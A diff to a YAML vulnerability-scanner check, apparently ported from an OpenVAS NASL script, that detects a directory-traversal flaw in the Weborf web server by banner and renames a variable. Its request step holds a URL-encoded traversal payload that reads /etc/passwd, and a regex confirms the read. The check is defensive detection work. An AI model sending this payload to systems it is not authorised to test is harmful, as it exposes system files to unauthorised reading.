@@ -40,7 +40,7 @@ author: noctis
 version: "1.0.0"
 references:
   - "https://www.securityfocus.com/bid/43016"
-  # OpenVAS/Greenbone NASL 2010/gb_weborf_42340.nasl (GPL-2.0-only)
+  # OpenVAS/Greenbone NASL 2010/gb_weborf_43016.nasl (GPL-2.0-only)
 
 steps:
   - id: init-path
@@ -75,7 +75,7 @@ steps:
 
   - id: init-server
     action: set_var
-    var_name: is_play
+    var_name: is_weborf
     var_value: false
 
   - id: banner
@@ -89,21 +89,21 @@ steps:
     action: script
     code: |
       type_of(front.banner) == "string" && egrep("(?mi)^Server:[ \\t]*Weborf", front.banner) != ""
-    store_as: is_play
+    store_as: is_weborf
 
   - id: read-file
     action: tcp_connect
     port: "{{port}}"
     send: "GET /..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     timeout_secs: 10
-    condition: "is_play"
+    condition: "is_weborf"
     store_as: probe
 
   - id: content
     action: script
     code: |
       type_of(probe.banner) == "string" && ereg("^HTTP/1\\.[01] 200", probe.banner) && egrep("(?m)^root:[^:\\r\\n]*:0:[01]:", probe.banner) != ""
-    condition: "is_play"
+    condition: "is_weborf"
     store_as: hit
 
   - id: control
